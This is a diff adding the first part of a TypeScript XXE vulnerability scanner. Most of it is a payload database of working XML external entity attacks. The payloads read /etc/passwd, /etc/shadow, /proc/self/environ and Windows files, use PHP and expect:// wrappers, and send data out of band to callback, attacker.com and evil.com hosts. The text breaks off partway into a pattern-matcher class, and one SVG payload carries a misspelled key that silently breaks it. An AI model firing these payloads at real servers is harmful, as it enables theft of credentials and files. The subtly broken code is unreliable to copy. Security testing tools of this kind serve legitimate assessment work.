@@ -1,0 +1,1936 @@
+     1→/**
+     2→ * XML External Entity (XXE) Vulnerability Scanner - Production Ready
+     3→ * 
+     4→ * A comprehensive security scanner for detecting XXE vulnerabilities including:
+     5→ * - Basic XXE (File Read) - Direct file exfiltration via entity injection
+     6→ * - Parameter Entity XXE - Advanced parameter entity attacks
+     7→ * - Blind XXE (OOB - Out of Band) - Data exfiltration via external connections
+     8→ * - Error-Based XXE - Extracting data through error messages
+     9→ * - Encoding Bypass XXE - UTF-7, UTF-16, EBCDIC encoded payloads
+    10→ * - DoS Detection (Billion Laughs) - Entity expansion denial of service
+    11→ * 
+    12→ * REAL TESTING CAPABILITIES:
+    13→ * - Sends actual HTTP requests to target URLs
+    14→ * - Analyzes response bodies for file content patterns
+    15→ * - Detects base64 encoded file contents
+    16→ * - Identifies error messages indicating XXE processing
+    17→ * - Measures timing differences for blind XXE detection
+    18→ * 
+    19→ * @version 2.0.0 Production Ready
+    20→ */
+    21→
+    22→import { serve } from "bun";
+    23→
+    24→// ============================================================================
+    25→// Types & Interfaces
+    26→// ============================================================================
+    27→
+    28→/**
+    29→ * XXE payload type classification
+    30→ */
+    31→export enum XXEPayloadType {
+    32→  BASIC_FILE_READ = 'basic_file_read',
+    33→  PARAMETER_ENTITY = 'parameter_entity',
+    34→  BLIND_OOB_HTTP = 'blind_oob_http',
+    35→  BLIND_OOB_DNS = 'blind_oob_dns',
+    36→  UTF7_ENCODED = 'utf7_encoded',
+    37→  UTF16_ENCODED = 'utf16_encoded',
+    38→  CONTENT_TYPE_XML = 'content_type_xml',
+    39→  CONTENT_TYPE_MODIFIED = 'content_type_modified',
+    40→  FILE_UPLOAD_SVG = 'file_upload_svg',
+    41→  SOAP_ENVELOPE = 'soap_envelope',
+    42→  ERROR_BASED = 'error_based',
+    43→  PHP_WRAPPER = 'php_wrapper',
+    44→  EXTERNAL_DTD = 'external_dtd'
+    45→}
+    46→
+    47→/**
+    48→ * Content-Type variations for XXE testing
+    49→ */
+    50→export enum ContentType {
+    51→  APPLICATION_XML = 'application/xml',
+    52→  TEXT_XML = 'text/xml',
+    53→  APPLICATION_ATOM_XML = 'application/atom+xml',
+    54→  IMAGE_SVG_XML = 'image/svg+xml',
+    55→  APPLICATION_SOAP_XML = 'application/soap+xml',
+    56→  APPLICATION_XHTML_XML = 'application/xhtml+xml',
+    57→  TEXT_HTML = 'text/html',
+    58→  APPLICATION_JSON = 'application/json',
+    59→  APPLICATION_OCTET_STREAM = 'application/octet-stream'
+    60→}
+    61→
+    62→/**
+    63→ * Vulnerability severity levels
+    64→ */
+    65→export enum Severity {
+    66→  CRITICAL = 'critical',
+    67→  HIGH = 'high',
+    68→  MEDIUM = 'medium',
+    69→  LOW = 'low',
+    70→  INFO = 'info'
+    71→}
+    72→
+    73→/**
+    74→ * Target operating system for file paths
+    75→ */
+    76→export enum TargetOS {
+    77→  UNIX = 'unix',
+    78→  WINDOWS = 'windows',
+    79→  BOTH = 'both'
+    80→}
+    81→
+    82→/**
+    83→ * Result of a single XXE payload test
+    84→ */
+    85→export interface XXEPayloadResult {
+    86→  payloadType: XXEPayloadType;
+    87→  payload: string;
+    88→  contentType: ContentType;
+    89→  vulnerable: boolean;
+    90→  confidence: number; // 0.0 to 1.0
+    91→  evidence?: string;
+    92→  responseCode?: number;
+    93→  responseSize?: number;
+    94→  responseTime?: number;
+    95→  matchedPattern?: string;
+    96→  oobTriggered?: boolean;
+    97→  detectedFileContent?: string;
+    98→  errorMessages?: string[];
+    99→  responseBodySnippet?: string;
+   100→}
+   101→
+   102→/**
+   103→ * Complete XXE scan results
+   104→ */
+   105→export interface XXEScanResult {
+   106→  target: string;
+   107→  timestamp: string;
+   108→  totalPayloadsTested: number;
+   109→  vulnerabilitiesFound: number;
+   110→  results: XXEPayloadResult[];
+   111→  summary: XXEScanSummary;
+   112→  detectedOS: TargetOS;
+   113→  baselineResponse?: BaselineInfo;
+   114→}
+   115→
+   116→/**
+   117→ * Scan summary statistics
+   118→ */
+   119→export interface XXEScanSummary {
+   120→  byPayloadType: Record<string, { tested: number; found: number }>;
+   121→  bySeverity: Record<Severity, number>;
+   122→  topVulnerabilities: XXEPayloadResult[];
+   123→  scanDuration: number;
+   124→  vulnerabilities: XXEVulnerability[];
+   125→}
+   126→
+   127→/**
+   128→ * Baseline response information
+   129→ */
+   130→export interface BaselineInfo {
+   131→  statusCode: number;
+   132→  bodyLength: number;
+   133→  responseTime: number;
+   134→  bodySnippet: string;
+   135→}
+   136→
+   137→/**
+   138→ * Scanner configuration options
+   139→ */
+   140→export interface XXEScannerConfig {
+   141→  targetUrl: string;
+   142→  method?: 'GET' | 'POST' | 'PUT';
+   143→  headers?: Record<string, string>;
+   144→  timeout?: number;
+   145→  concurrency?: number;
+   146→  targetOS?: TargetOS;
+   147→  includePayloadTypes?: XXEPayloadType[];
+   148→  excludePayloadTypes?: XXEPayloadType[];
+   149→  oobCallbackUrl?: string;
+   150→  oobCallbackDomain?: string;
+   151→  enableDosTesting?: boolean;
+   152→  followRedirects?: boolean;
+   153→  customTargetFiles?: string[];
+   154→  maxPayloadsPerType?: number;
+   155→  verboseLogging?: boolean;
+   156→}
+   157→
+   158→/**
+   159→ * Detected vulnerability information
+   160→ */
+   161→export interface XXEVulnerability {
+   162→  id: string;
+   163→  type: string;
+   164→  severity: Severity;
+   165→  title: string;
+   166→  description: string;
+   167→  payload: string;
+   168→  contentType: ContentType;
+   169→  evidence: string;
+   170→  confidence: number;
+   171→  remediation: string;
+   172→  cveReferences: string[];
+   173→  owaspCategory: string;
+   174→  impact: {
+   175→    dataExposure: boolean;
+   176→    dosPossible: boolean;
+   177→    ssrfPossible: boolean;
+   178→  };
+   179→}
+   180→
+   181→// ============================================================================
+   182→// Real XXE Payload Database (Production Payloads)
+   183→// ============================================================================
+   184→
+   185→/**
+   186→ * Production-ready XXE payload database with real attack vectors
+   187→ */
+   188→class XXEPayloadDatabase {
+   189→  private payloads: Map<XXEPayloadType, { xml: string; contentType: ContentType }[]> = new Map();
+   190→  
+   191→  constructor() {
+   192→    this.initializePayloads();
+   193→  }
+   194→
+   195→  private initializePayloads(): void {
+   196→    this.initBasicFileRead();
+   197→    this.initParameterEntity();
+   198→    this.initBlindOOB();
+   199→    this.initEncodedPayloads();
+   200→    this.initContentTypeVariations();
+   201→    this.initFileUploadPayloads();
+   202→    this.initProtocolPayloads();
+   203→    this.initErrorBasedPayloads();
+   204→    this.initPhpWrapperPayloads();
+   205→    this.initExternalDtdPayloads();
+   206→  }
+   207→
+   208→  /**
+   209→   * Basic File Read XXE payloads - Most common and effective
+   210→   */
+   211→  private initBasicFileRead(): void {
+   212→    const payloads: { xml: string; contentType: ContentType }[] = [];
+   213→
+   214→    // Unix /etc/passwd - Primary target
+   215→    payloads.push({
+   216→      xml: `<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><root>&xxe;</root>`,
+   217→      contentType: ContentType.APPLICATION_XML,
+   218→    });
+   219→
+   220→    // Unix /etc/shadow - High value target
+   221→    payloads.push({
+   222→      xml: `<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/shadow">]><root>&xxe;</root>`,
+   223→      contentType: ContentType.APPLICATION_XML,
+   224→    });
+   225→
+   226→    // Unix /etc/hosts
+   227→    payloads.push({
+   228→      xml: `<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/hosts">]><root>&xxe;</root>`,
+   229→      contentType: ContentType.APPLICATION_XML,
+   230→    });
+   231→
+   232→    // Windows win.ini
+   233→    payloads.push({
+   234→      xml: `<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///c:/windows/win.ini">]><root>&xxe;</root>`,
+   235→      contentType: ContentType.APPLICATION_XML,
+   236→    });
+   237→
+   238→    // Windows hosts file
+   239→    payloads.push({
+   240→      xml: `<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///c:/windows/system32/drivers/etc/hosts">]><root>&xxe;</root>`,
+   241→      contentType: ContentType.APPLICATION_XML,
+   242→    });
+   243→
+   244→    // /proc/self/environ - Environment variable leak
+   245→    payloads.push({
+   246→      xml: `<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///proc/self/environ">]><root>&xxe;</root>`,
+   247→      contentType: ContentType.APPLICATION_XML,
+   248→    });
+   249→
+   250→    // /etc/hostname
+   251→    payloads.push({
+   252→      xml: `<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/hostname">]><root>&xxe;</root>`,
+   253→      contentType: ContentType.APPLICATION_XML,
+   254→    });
+   255→
+   256→    // Alternative DOCTYPE syntax
+   257→    payloads.push({
+   258→      xml: `<?xml version="1.0"?>
+   259→<!DOCTYPE root [
+   260→  <!ENTITY xxe SYSTEM "file:///etc/passwd">
+   261→]>
+   262→<root><data>&xxe;</data></root>`,
+   263→      contentType: ContentType.APPLICATION_XML,
+   264→    });
+   265→
+   266→    // With CDATA wrapper
+   267→    payloads.push({
+   268→      xml: `<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><foo><![CDATA[&xxe;]]></foo>`,
+   269→      contentType: ContentType.APPLICATION_XML,
+   270→    });
+   271→
+   272→    // Attribute injection
+   273→    payloads.push({
+   274→      xml: `<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><foo attr="&xxe;"></foo>`,
+   275→      contentType: ContentType.APPLICATION_XML,
+   276→    });
+   277→
+   278→    // Comment extraction
+   279→    payloads.push({
+   280→      xml: `<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><foo><!-- &xxe; --></foo>`,
+   281→      contentType: ContentType.APPLICATION_XML,
+   282→    });
+   283→
+   284→    this.payloads.set(XXEPayloadType.BASIC_FILE_READ, payloads);
+   285→  }
+   286→
+   287→  /**
+   288→   * Parameter Entity XXE payloads - For advanced attacks
+   289→   */
+   290→  private initParameterEntity(): void {
+   291→    const payloads: { xml: string; contentType: ContentType }[] = [];
+   292→
+   293→    // Standard parameter entity
+   294→    payloads.push({
+   295→      xml: `<?xml version="1.0"?>
+   296→<!DOCTYPE foo [
+   297→  <!ENTITY % xxe SYSTEM "file:///etc/passwd">
+   298→  %xxe;
+   299→]>
+   300→<foo></foo>`,
+   301→      contentType: ContentType.APPLICATION_XML,
+   302→    });
+   303→
+   304→    // Parameter entity with different name
+   305→    payloads.push({
+   306→      xml: `<?xml version="1.0"?>
+   307→<!DOCTYPE foo [
+   308→  <!ENTITY % dtd SYSTEM "file:///etc/passwd">
+   309→  %dtd;
+   310→]>
+   311→<foo>test</foo>`,
+   312→      contentType: ContentType.APPLICATION_XML,
+   313→    });
+   314→
+   315→    // Nested parameter entities (common bypass)
+   316→    payloads.push({
+   317→      xml: `<?xml version="1.0"?>
+   318→<!DOCTYPE foo [
+   319→  <!ENTITY % file SYSTEM "file:///etc/passwd">
+   320→  <!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'file:///etc/passwd'>">
+   321→  %eval;
+   322→  %exfil;
+   323→]>
+   324→<foo>&exfil;</foo>`,
+   325→      contentType: ContentType.APPLICATION_XML,
+   326→    });
+   327→
+   328→    // Parameter entity for Windows
+   329→    payloads.push({
+   330→      xml: `<?xml version="1.0"?>
+   331→<!DOCTYPE foo [
+   332→  <!ENTITY % win SYSTEM "file:///C:/Windows/win.ini">
+   333→  %win;
+   334→]>
+   335→<foo></foo>`,
+   336→      contentType: ContentType.APPLICATION_XML,
+   337→    });
+   338→
+   339→    // PHP filter wrapper via parameter entity
+   340→    payloads.push({
+   341→      xml: `<?xml version="1.0"?>
+   342→<!DOCTYPE foo [
+   343→  <!ENTITY % data SYSTEM "php://filter/read=convert.base64-encode/resource=/etc/passwd">
+   344→  %data;
+   345→]>
+   346→<foo></foo>`,
+   347→      contentType: ContentType.APPLICATION_XML,
+   348→    });
+   349→
+   350→    // Classic error-based parameter entity
+   351→    payloads.push({
+   352→      xml: `<?xml version="1.0"?>
+   353→<!DOCTYPE foo [
+   354→  <!ENTITY % file SYSTEM "file:///etc/passwd">
+   355→  <!ENTITY % error "<!ENTITY &#x25; exfil SYSTEM 'file://nonexistent/%file;'>">
+   356→  %error;
+   357→  %exfil;
+   358→]>`,
+   359→      contentType: ContentType.APPLICATION_XML,
+   360→    });
+   361→
+   362→    this.payloads.set(XXEPayloadType.PARAMETER_ENTITY, payloads);
+   363→  }
+   364→
+   365→  /**
+   366→   * Blind OOB (Out-of-Band) XXE payloads
+   367→   */
+   368→  private initBlindOOB(): void {
+   369→    const payloads: { xml: string; contentType: ContentType }[] = [];
+   370→    const callbackUrl = '{CALLBACK_URL}';
+   371→    const callbackDomain = '{CALLBACK_DOMAIN}';
+   372→
+   373→    // HTTP OOB - Basic callback
+   374→    payloads.push({
+   375→      xml: `<?xml version="1.0"?>
+   376→<!DOCTYPE foo [<!ENTITY xxe SYSTEM "${callbackUrl}?data=xxe-test">]>
+   377→<foo>&xxe;</foo>`,
+   378→      contentType: ContentType.APPLICATION_XML,
+   379→    });
+   380→
+   381→    // HTTP OOB - With file read attempt
+   382→    payloads.push({
+   383→      xml: `<?xml version="1.0"?>
+   384→<!DOCTYPE foo [
+   385→  <!ENTITY % file SYSTEM "file:///etc/passwd">
+   386→  <!ENTITY % dtd "<!ENTITY &#x25; exfil SYSTEM '${callbackUrl}?data=%file;'>">
+   387→  %dtd;
+   388→  %exfil;
+   389→]>
+   390→<foo></foo>`,
+   391→      contentType: ContentType.APPLICATION_XML,
+   392→    });
+   393→
+   394→    // DNS OOB - Subdomain based
+   395→    payloads.push({
+   396→      xml: `<?xml version="1.0"?>
+   397→<!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://${callbackDomain}/">]>
+   398→<foo>&xxe;</foo>`,
+   399→      contentType: ContentType.APPLICATION_XML,
+   400→    });
+   401→
+   402→    // DNS OOB - Unique per request
+   403→    payloads.push({
+   404→      xml: `<?xml version="1.0"?>
+   405→<!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://${Date.now()}.${callbackDomain}/">]>
+   406→<foo>&xxe;</foo>`,
+   407→      contentType: ContentType.APPLICATION_XML,
+   408→    });
+   409→
+   410→    // FTP OOB
+   411→    payloads.push({
+   412→      xml: `<?xml version="1.0"?>
+   413→<!DOCTYPE foo [<!ENTITY xxe SYSTEM "ftp://attacker.com:21/test">]>
+   414→<foo>&xxe;</foo>`,
+   415→      contentType: ContentType.APPLICATION_XML,
+   416→    });
+   417→
+   418→    // SMB OOB (Windows specific)
+   419→    payloads.push({
+   420→      xml: `<?xml version="1.0"?>
+   421→<!DOCTYPE foo [<!ENTITY xxe SYSTEM "\\\\attacker.com\\share\\file">]>
+   422→<foo>&xxe;</foo>`,
+   423→      contentType: ContentType.APPLICATION_XML,
+   424→    });
+   425→
+   426→    // HTTPS variant
+   427→    payloads.push({
+   428→      xml: `<?xml version="1.0"?>
+   429→<!DOCTYPE foo [<!ENTITY xxe SYSTEM "https://attacker.com/callback">]>
+   430→<foo>&xxe;</foo>`,
+   431→      contentType: ContentType.APPLICATION_XML,
+   432→    });
+   433→
+   434→    this.payloads.set(XXEPayloadType.BLIND_OOB_HTTP, payloads);
+   435→    this.payloads.set(XXEPayloadType.BLIND_OOB_DNS, []);
+   436→  }
+   437→
+   438→  /**
+   439→   * Encoded XXE payloads (UTF-7, UTF-16)
+   440→   */
+   441→  private initEncodedPayloads(): void {
+   442→    const payloadsUtf7: { xml: string; contentType: ContentType }[] = [];
+   443→    const payloadsUtf16: { xml: string; contentType: ContentType }[] = [];
+   444→
+   445→    // UTF-7 encoded XXE
+   446→    payloadsUtf7.push({
+   447→      xml: '+ADw-?xml version="1.0"?+AD4-+ADw-!DOCTYPE foo +AFs-+ADw-!ENTITY xxe SYSTEM +ACI-file:///etc/passwd+ACI-+AD4-+AF0-+AD4-+ADw-foo+AD4-+ACY-xxe;+ADw-/foo+AD4-',
+   448→      contentType: ContentType.TEXT_HTML,
+   449→    });
+   450→
+   451→    // UTF-16 Big Endian
+   452→    payloadsUtf16.push({
+   453→      xml: this.toUtf16BE('<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><foo>&xxe;</foo>'),
+   454→      contentType: ContentType.APPLICATION_XML,
+   455→    });
+   456→
+   457→    // UTF-16 Little Endian
+   458→    payloadsUtf16.push({
+   459→      xml: this.toUtf16LE('<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><foo>&xxe;</foo>'),
+   460→      contentType: ContentType.APPLICATION_XML,
+   461→    });
+   462→
+   463→    this.payloads.set(XXEPayloadType.UTF7_ENCODED, payloadsUtf7);
+   464→    this.payloads.set(XXEPayloadType.UTF16_ENCODED, payloadsUtf16);
+   465→  }
+   466→
+   467→  /**
+   468→   * Convert string to UTF-16 Big Endian
+   469→   */
+   470→  private toUtf16BE(str: string, includeBOM: boolean = true): string {
+   471→    let result = includeBOM ? '\xFE\xFF' : '';
+   472→    for (let i = 0; i < str.length; i++) {
+   473→      const code = str.charCodeAt(i);
+   474→      result += String.fromCharCode((code >> 8) & 0xFF);
+   475→      result += String.fromCharCode(code & 0xFF);
+   476→    }
+   477→    return result;
+   478→  }
+   479→
+   480→  /**
+   481→   * Convert string to UTF-16 Little Endian
+   482→   */
+   483→  private toUtf16LE(str: string): string {
+   484→    let result = '\xFF\xFE';
+   485→    for (let i = 0; i < str.length; i++) {
+   486→      const code = str.charCodeAt(i);
+   487→      result += String.fromCharCode(code & 0xFF);
+   488→      result += String.fromCharCode((code >> 8) & 0xFF);
+   489→    }
+   490→    return result;
+   491→  }
+   492→
+   493→  /**
+   494→   * Content-Type variation payloads
+   495→   */
+   496→  private initContentTypeVariations(): void {
+   497→    const payloadsAppXml: { xml: string; contentType: ContentType }[] = [];
+   498→    const payloadsModified: { xml: string; contentType: ContentType }[] = [];
+   499→
+   500→    // Standard application/xml
+   501→    payloadsAppXml.push({
+   502→      xml: '<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><foo>&xxe;</foo>',
+   503→      contentType: ContentType.APPLICATION_XML,
+   504→    });
+   505→
+   506→    // text/xml
+   507→    payloadsAppXml.push({
+   508→      xml: '<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><foo>&xxe;</foo>',
+   509→      contentType: ContentType.TEXT_XML,
+   510→    });
+   511→
+   512→    // JSON content-type with XML body (bypass)
+   513→    payloadsModified.push({
+   514→      xml: '<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><foo>&xxe;</foo>',
+   515→      contentType: ContentType.APPLICATION_JSON,
+   516→    });
+   517→
+   518→    // Octet-stream
+   519→    payloadsModified.push({
+   520→      xml: '<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><foo>&xxe;</foo>',
+   521→      contentType: ContentType.APPLICATION_OCTET_STREAM,
+   522→    });
+   523→
+   524→    // HTML content-type
+   525→    payloadsModified.push({
+   526→      xml: '<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><foo>&xxe;</foo>',
+   527→      contentType: ContentType.TEXT_HTML,
+   528→    });
+   529→
+   530→    // Atom XML
+   531→    payloadsModified.push({
+   532→      xml: '<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><foo>&xxe;</foo>',
+   533→      contentType: ContentType.APPLICATION_ATOM_XML,
+   534→    });
+   535→
+   536→    this.payloads.set(XXEPayloadType.CONTENT_TYPE_XML, payloadsAppXml);
+   537→    this.payloads.set(XXEPayloadType.CONTENT_TYPE_MODIFIED, payloadsModified);
+   538→  }
+   539→
+   540→  /**
+   541→   * SVG file upload payloads
+   542→   */
+   543→  private initFileUploadPayloads(): void {
+   544→    const svgPayloads: { xml: string; contentType: ContentType }[] = [];
+   545→
+   546→    // Basic SVG with XXE
+   547→    svgPayloads.push({
+   548→      xml: `<?xml version="1.0" encoding="UTF-8"?>
+   549→<!DOCTYPE svg [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>
+   550→<svg xmlns="http://www.w3.org/2000/svg" width="100" height="100">
+   551→  <text x="10" y="20">&xxe;</text>
+   552→</svg>`,
+   553→     ContentType: ContentType.IMAGE_SVG_XML,
+   554→    });
+   555→
+   556→    // SVG with animate
+   557→    svgPayloads.push({
+   558→      xml: `<?xml version="1.0" encoding="UTF-8"?>
+   559→<!DOCTYPE svg PUBLIC "-//W3C//DTD SVG 1.1//EN" "http://www.w3.org/Graphics/SVG/1.1/DTD/svg11.dtd"[
+   560→<!ENTITY xxe SYSTEM "file:///etc/passwd">
+   561→]>
+   562→<svg xmlns="http://www.w3.org/2000/svg">
+   563→  <rect width="100" height="100"/>
+   564→  <animate attributeName="fill" values="&xxe;"/>
+   565→</svg>`,
+   566→      contentType: ContentType.IMAGE_SVG_XML,
+   567→    });
+   568→
+   569→    this.payloads.set(XXEPayloadType.FILE_UPLOAD_SVG, svgPayloads);
+   570→  }
+   571→
+   572→  /**
+   573→   * Protocol-specific payloads (SOAP)
+   574→   */
+   575→  private initProtocolPayloads(): void {
+   576→    const soapPayloads: { xml: string; contentType: ContentType }[] = [];
+   577→
+   578→    // SOAP envelope with XXE
+   579→    soapPayloads.push({
+   580→      xml: `<?xml version="1.0"?>
+   581→<SOAP-ENV:Envelope xmlns:SOAP-ENV="http://schemas.xmlsoap.org/soap/envelope/"
+   582→                   SOAP-ENV:encodingStyle="http://schemas.xmlsoap.org/soap/encoding/">
+   583→  <!DOCTYPE SOAP-ENV:Envelope [
+   584→    <!ENTITY xxe SYSTEM "file:///etc/passwd">
+   585→  ]>
+   586→  <SOAP-ENV:Body>
+   587→    <m:GetStockPrice xmlns:m="http://example.org">
+   588→      <Symbol>&xxe;</Symbol>
+   589→    </m:GetStockPrice>
+   590→  </SOAP-ENV:Body>
+   591→</SOAP-ENV:Envelope>`,
+   592→      contentType: ContentType.APPLICATION_SOAP_XML,
+   593→    });
+   594→
+   595→    // SOAP alternative namespace
+   596→    soapPayloads.push({
+   597→      xml: `<soapenv:Envelope xmlns:soapenv="http://schemas.xmlsoap.org/soap/envelope/">
+   598→  <!DOCTYPE soapenv:Envelope [
+   599→    <!ENTITY xxe SYSTEM "file:///etc/passwd">
+   600→  ]>
+   601→  <soapenv:Header/>
+   602→  <soapenv:Body>
+   603→    <Request>
+   604→      <Data>&xxe;</Data>
+   605→    </Request>
+   606→  </soapenv:Body>
+   607→</soapenv:Envelope>`,
+   608→      contentType: ContentType.APPLICATION_SOAP_XML,
+   609→    });
+   610→
+   611→    this.payloads.set(XXEPayloadType.SOAP_ENVELOPE, soapPayloads);
+   612→  }
+   613→
+   614→  /**
+   615→   * Error-based XXE detection payloads
+   616→   */
+   617→  private initErrorBasedPayloads(): void {
+   618→    const payloads: { xml: string; contentType: ContentType }[] = [];
+   619→
+   620→    // Trigger error revealing file path
+   621→    payloads.push({
+   622→      xml: `<?xml version="1.0"?>
+   623→<!DOCTYPE foo [
+   624→  <!ENTITY xxe SYSTEM "file:///nonexistent/etc/passwd">
+   625→]>
+   626→<foo>&xxe;</foo>`,
+   627→      contentType: ContentType.APPLICATION_XML,
+   628→    });
+   629→
+   630→    // Invalid URI scheme
+   631→    payloads.push({
+   632→      xml: `<?xml version="1.0"?>
+   633→<!DOCTYPE foo [<!ENTITY xxe SYSTEM "gopher://localhost:70/etc/passwd">]>
+   634→<foo>&xxe;</foo>`,
+   635→      contentType: ContentType.APPLICATION_XML,
+   636→    });
+   637→
+   638→    // Non-existent DTD
+   639→    payloads.push({
+   640→      xml: `<?xml version="1.0"?>
+   641→<!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://localhost/nonexistent.dtd">]>
+   642→<foo>&xxe;</foo>`,
+   643→      contentType: ContentType.APPLICATION_XML,
+   644→    });
+   645→
+   646→    // Expect wrapper (PHP)
+   647→    payloads.push({
+   648→      xml: `<?xml version="1.0"?>
+   649→<!DOCTYPE foo [<!ENTITY xxe SYSTEM "expect://id">]>
+   650→<foo>&xxe;</foo>`,
+   651→      contentType: ContentType.APPLICATION_XML,
+   652→    });
+   653→
+   654→    this.payloads.set(XXEPayloadType.ERROR_BASED, payloads);
+   655→  }
+   656→
+   657→  /**
+   658→   * PHP Wrapper payloads
+   659→   */
+   660→  private initPhpWrapperPayloads(): void {
+   661→    const payloads: { xml: string; contentType: ContentType }[] = [];
+   662→
+   663→    // php://filter base64 encode
+   664→    payloads.push({
+   665→      xml: `<?xml version="1.0"?>
+   666→<!DOCTYPE foo [<!ENTITY xxe SYSTEM "php://filter/read=convert.base64-encode/resource=/etc/passwd">]>
+   667→<foo>&xxe;</foo>`,
+   668→      contentType: ContentType.APPLICATION_XML,
+   669→    });
+   670→
+   671→    // php://filter multiple filters
+   672→    payloads.push({
+   673→      xml: `<?xml version="1.0"?>
+   674→<!DOCTYPE foo [<!ENTITY xxe SYSTEM "php://filter/read=convert.base64-encode|convert.base64-encode/resource=/etc/passwd">]>
+   675→<foo>&xxe;</foo>`,
+   676→      contentType: ContentType.APPLICATION_XML,
+   677→    });
+   678→
+   679→    // php://input
+   680→    payloads.push({
+   681→      xml: `<?xml version="1.0"?>
+   682→<!DOCTYPE foo [<!ENTITY xxe SYSTEM "php://input">]>
+   683→<foo>&xxe;</foo>`,
+   684→      contentType: ContentType.APPLICATION_XML,
+   685→    });
+   686→
+   687→    // zlib compression
+   688→    payloads.push({
+   689→      xml: `<?xml version="1.0"?>
+   690→<!DOCTYPE foo [<!ENTITY xxe SYSTEM "compress.zlib://data://text/plain,test">]>
+   691→<foo>&xxe;</foo>`,
+   692→      contentType: ContentType.APPLICATION_XML,
+   693→    });
+   694→
+   695→    this.payloads.set(XXEPayloadType.PHP_WRAPPER, payloads);
+   696→  }
+   697→
+   698→  /**
+   699→   * External DTD payloads
+   700→   */
+   701→  private initExternalDtdPayloads(): void {
+   702→    const payloads: { xml: string; contentType: ContentType }[] = [];
+   703→
+   704→    // External DTD inclusion
+   705→    payloads.push({
+   706→      xml: `<?xml version="1.0"?>
+   707→<!DOCTYPE foo [
+   708→  <!ENTITY % dtd SYSTEM "http://evil.com/evil.dtd">
+   709→  %dtd;
+   710→]>
+   711→<foo>&exfil;</foo>`,
+   712→      contentType: ContentType.APPLICATION_XML,
+   713→    });
+   714→
+   715→    // Local DTD inclusion
+   716→    payloads.push({
+   717→      xml: `<?xml version="1.0"?>
+   718→<!DOCTYPE foo SYSTEM "/usr/share/xml/xhtml/xhtml-lat1.ent">
+   719→<foo>&xxe;</foo>`,
+   720→      contentType: ContentType.APPLICATION_XML,
+   721→    });
+   722→
+   723→    this.payloads.set(XXEPayloadType.EXTERNAL_DTD, payloads);
+   724→  }
+   725→
+   726→  /**
+   727→   * Get payloads by type
+   728→   */
+   729→  getByType(type: XXEPayloadType): { xml: string; contentType: ContentType }[] {
+   730→    return this.payloads.get(type) || [];
+   731→  }
+   732→
+   733→  /**
+   734→   * Get all payloads
+   735→   */
+   736→  getAll(): Map<XXEPayloadType, { xml: string; contentType: ContentType }[]> {
+   737→    return this.payloads;
+   738→  }
+   739→
+   740→  /**
+   741→   * Get total payload count
+   742→   */
+   743→  getTotalCount(): number {
+   744→    let count = 0;
+   745→    for (const payloads of this.payloads.values()) {
+   746→      count += payloads.length;
+   747→    }
+   748→    return count;
+   749→  }
+   750→
+   751→  /**
+   752→   * Get filtered payloads
+   753→   */
+   754→  getFiltered(
+   755→    includeTypes?: XXEPayloadType[],
+   756→    excludeTypes?: XXEPayloadType[],
+   757→    maxPerType?: number
+   758→  ): Map<XXEPayloadType, { xml: string; contentType: ContentType }[]> {
+   759→    const result = new Map<XXEPayloadType, { xml: string; contentType: ContentType }[]>();
+   760→
+   761→    for (const [type, payloads] of this.payloads) {
+   762→      if (excludeTypes && excludeTypes.includes(type)) continue;
+   763→      if (!includeTypes || includeTypes.includes(type)) {
+   764→        result.set(type, maxPerType ? payloads.slice(0, maxPerType) : payloads);
+   765→      }
+   766→    }
+   767→
+   768→    return result;
+   769→  }
+   770→
+   771→  /**
+   772→   * Update OOB URLs in payloads
+   773→   */
+   774→  updateOobUrls(httpCallback: string, dnsDomain: string): void {
+   775→    const updatePayloads = (payloadList: { xml: string; contentType: ContentType }[]) => {
+   776→      return payloadList.map(p => ({
+   777→        ...p,
+   778→        xml: p.xml
+   779→          .replace(/\{CALLBACK_URL\}/g, httpCallback)
+   780→          .replace(/\{CALLBACK_DOMAIN\}/g, dnsDomain)
+   781→      }));
+   782→    };
+   783→
+   784→    const httpPayloads = this.payloads.get(XXEPayloadType.BLIND_OOB_HTTP);
+   785→    if (httpPayloads) {
+   786→      this.payloads.set(XXEPayloadType.BLIND_OOB_HTTP, updatePayloads(httpPayloads));
+   787→    }
+   788→
+   789→    const dnsPayloads = this.payloads.get(XXEPayloadType.BLIND_OOB_DNS);
+   790→    if (dnsPayloads) {
+   791→      this.payloads.set(XXEPayloadType.BLIND_OOB_DNS, updatePayloads(dnsPayloads));
+   792→    }
+   793→  }
+   794→}
+   795→
+   796→// ============================================================================
+   797→// Production Pattern Matching Engine
+   798→// ============================================================================
+   799→
+   800→/**
+   801→ * Response pattern matching for detecting successful XXE exploitation
+   802→ * Uses real file signatures and content patterns
+   803→ */
+   804→class XXEPatternMatcher {
+   805→  // Unix/Linux file content signatures
